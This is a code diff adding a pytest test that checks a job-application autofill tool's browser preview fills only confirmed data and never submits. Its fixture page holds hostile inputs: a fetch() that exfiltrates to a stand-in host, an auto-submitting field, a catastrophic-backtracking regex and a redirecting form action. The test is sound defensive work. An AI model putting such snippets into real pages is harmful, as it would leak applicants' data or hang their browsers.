@@ -154,3 +154,118 @@ def test_browser_adapters_challenges_and_generic_fallback():
                 await instance.close()
 
     asyncio.run(exercise())
+
+@pytest.mark.skipif(not shutil.which("chromium") or not os.environ.get("DISPLAY"), reason="Requires visible Chromium")
+def test_filled_preview_uses_confirmed_data_and_never_dispatches(tmp_path, monkeypatch):
+    source = b"""
+    <script>fetch("https://synthetic.example/exfiltrate", {method:"POST"})</script>
+    <form action="https://synthetic.example/submit" method="post">
+    <section data-step="1">
+      <label>Full name<input id="name" required oninput="this.form.submit()"></label>
+      <label>First name<input id="first"></label>
+      <label>Preferred name<input id="preferred" pattern="(a+)+$"></label>
+      <label>Email<input id="email" required type="email"></label>
+      <label>Degree<select id="degree"><option value="b">Bachelor</option></select></label>
+      <fieldset><legend>Are you authorized to work in this country?</legend>
+        <label><input id="yes" type="radio" name="legal-work" required>Yes</label>
+        <label><input type="radio" name="legal-work">No</label>
+      </fieldset>
+      <label><input id="sponsor" type="checkbox">Do you require sponsorship?</label>
+      <label><input id="agreement" type="checkbox" required checked>I agree to the terms</label>
+      <button formaction="https://synthetic.example/submit-now">Next</button>
+    </section>
+    <section data-step="2" hidden>
+      <details><summary>Availability</summary>
+        <label>Earliest start date<input id="date" type="date" min="2027-01-01"></label>
+        <label>Preferred shift<select id="shift"><option>Day</option><option>Day</option></select></label>
+      </details>
+      <label>Resume<input id="resume" type="file" accept="application/pdf"></label>
+      <label>Cover letter<input id="letter" type="file"></label>
+      <label>Describe your Python experience<textarea id="screening"></textarea></label>
+      <button type="submit">Submit application</button>
+    </section></form>"""
+    pdf = b"%PDF-1.7 synthetic approved resume bytes"
+
+    async def exercise():
+        app, _, template_id = make_app(tmp_path)
+        service = app.state.browser_sessions
+        monkeypatch.setattr(browser, "fetch_application", lambda url, permit: source)
+        permitted_files = {"resume": ("approved", pdf), "letter": ("outdated", None)}
+        monkeypatch.setattr(service.applications, "browser_document", lambda application, version, kind: permitted_files[kind])
+        from test_resume_tailoring import seed
+        async with app.router.lifespan_context(app):
+            async with httpx.AsyncClient(transport=httpx.ASGITransport(app=app), base_url="http://test",
+                                         headers={"Authorization": "Bearer " + TOKEN}) as client:
+                _, career, _ = await seed(client, template_id)
+                await send(client, "/api/profile/sensitive", {
+                    "personal": {"full_name": "Synthetic Applicant", "preferred_name": "Synthetic",
+                                 "email_addresses": ["one@example.test", "two@example.test"],
+                                 "work_authorization": [{"country": "India", "authorized": True, "sponsorship_required": True}]},
+                    "confirmed_fields": ["personal.full_name", "personal.preferred_name", "personal.email_addresses",
+                                         "personal.work_authorization"],
+                }, method="PUT")
+                for question, answer in (("Earliest start date", "2027-03-15"), ("Preferred shift", "Day"),
+                                         ("Describe your Python experience", "Confirmed synthetic screening answer.")):
+                    item = await send(client, "/api/applications/answers", {"question": question, "answer": answer})
+                    await send(client, f"/api/applications/answers/{item['id']}/confirmation", {"expected_version": 1})
+                url = "https://synthetic.example/application"
+                job = await send(client, "/api/jobs/manual", {"title": "Synthetic opening", "application_url": url})
+                record = await send(client, "/api/applications", {"job_id": job["id"], "country": "India", "career_id": career["id"]})
+                path = f"/api/applications/{record['id']}/browser"
+                command = {"expected_version": record["version"], "expected_link": url}
+                run = await send(client, path, {**command, "permitted": True}, expected=202)
+                for _ in range(150):
+                    view = await send(client, path, method="GET")
+                    if view["status"] not in ("starting", "inspecting"):
+                        break
+                    await asyncio.sleep(.1)
+                assert view["status"] == "preview", view
+                fill = path + "/" + run["id"] + "/fill"
+                await send(client, fill, {**command, "expected_link": "https://other.example/"}, expected=409)
+                network = []
+                service.preview[3].context.on("request", lambda request: network.append(request.url))
+                view = await send(client, fill, command)
+                page = service.preview[3]
+                report = view["report"]
+                assert report["step_count"] == 2 and report["completion"]["filled"] == 7
+                assert report["completion"]["required_unresolved"] == 2
+                fields = {field["label"]: field["fill_status"] for field in report["fields"]}
+                assert fields["First name"] == "ambiguous"
+                assert fields["Preferred name"] == "validation_required"
+                assert await page.locator("#preferred").get_attribute("pattern") is None
+                assert fields["Email"] == "ambiguous"
+                assert fields["Preferred shift"] == "validation_required"
+                assert fields["Cover letter"] == "document_outdated"
+                assert await page.locator("#name").input_value() == "Synthetic Applicant"
+                assert await page.locator("#degree").input_value() == "Bachelor"
+                assert await page.locator("#yes").is_checked() and await page.locator("#sponsor").is_checked()
+                assert not await page.locator("#agreement").is_checked()
+                assert await page.locator("#date").input_value() == "2027-03-15"
+                assert await page.locator("#screening").input_value() == "Confirmed synthetic screening answer."
+                uploaded = await page.locator("#resume").evaluate("async node => [...new Uint8Array(await node.files[0].arrayBuffer())]")
+                assert bytes(uploaded) == pdf
+                assert await page.locator("#letter").evaluate("node => node.files.length") == 0
+                assert await page.locator("button:enabled").count() == 0
+                assert await page.locator("body").evaluate("node => node.inert")
+                await page.locator("form").evaluate("node => { node.action = 'https://synthetic.example/submit'; node.submit(); }")
+                await asyncio.sleep(.2)
+                assert network == []
+                assert "Synthetic Applicant" not in str(view) and "Confirmed synthetic screening answer" not in str(view)
+                assert pdf not in service.applications.path.read_bytes()
+                await send(client, path + "/manual", command, expected=403)
+                permitted_files["resume"] = ("outdated", None)
+                await send(client, path + "/manual", {**command, "authorized": True}, expected=409)
+                refreshed = (await send(client, fill, command))["report"]
+                assert any(field["label"] == "Resume" and field["fill_status"] == "document_outdated" for field in refreshed["fields"])
+                assert page.is_closed()
+                assert await service.preview[3].locator("#resume").evaluate("node => node.files.length") == 0
+                await send(client, "/api/profile/sensitive", {
+                    "personal": {"full_name": "Updated Synthetic Applicant"}, "confirmed_fields": ["personal.full_name"],
+                }, method="PUT")
+                await send(client, path + "/manual", {**command, "authorized": True}, expected=409)
+                await send(client, fill, command)
+                assert await send(client, path + "/manual", {**command, "authorized": True}) == {"url": url}
+                assert not service.preview
+                await send(client, fill, command, expected=409)
+
+    asyncio.run(exercise())
